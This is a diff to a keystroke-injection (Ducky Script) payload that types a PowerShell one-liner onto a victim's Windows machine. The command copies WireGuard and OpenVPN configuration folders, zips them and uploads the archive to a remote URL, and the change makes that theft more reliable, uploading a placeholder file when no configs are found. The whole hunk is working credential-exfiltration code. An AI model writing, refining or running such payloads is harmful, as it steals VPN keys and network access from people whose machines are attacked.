@@ -18,7 +18,9 @@ STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\wg';if(Test-Path
 STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;foreach($i in
 STRING  @("$env:PROGRAMDATA\WireGuard","$env:APPDATA\OpenVPN","$env:PROGRAMFILES\OpenVPN\config"))
-STRING  {if(Test-Path $i){Copy-Item $i $o -Recurse -Force -EA 0}};Compress-Archive -Path
+STRING  {if(Test-Path $i){Copy-Item $i ($o+'\'+(Split-Path $i -Leaf)) -Recurse -Force -EA
+STRING  0}};$c=@(Get-ChildItem $o -Recurse -File -EA 0).Count;if($c -gt 0){Compress-Archive -Path
 STRING  (Get-ChildItem ($o+'\*')|%{$_.FullName}) -DestinationPath ($env:TEMP+'\wg.zip') -Force;UD
-STRING  ($env:TEMP+'\wg.zip') 'wireguard-copy'"
+STRING  ($env:TEMP+'\wg.zip') 'wireguard-copy'}else{'Tiada konfig VPN'|Out-File ($o+'\_none.txt');UD
+STRING  ($o+'\_none.txt') 'wireguard-copy-none'}"
 ENTER
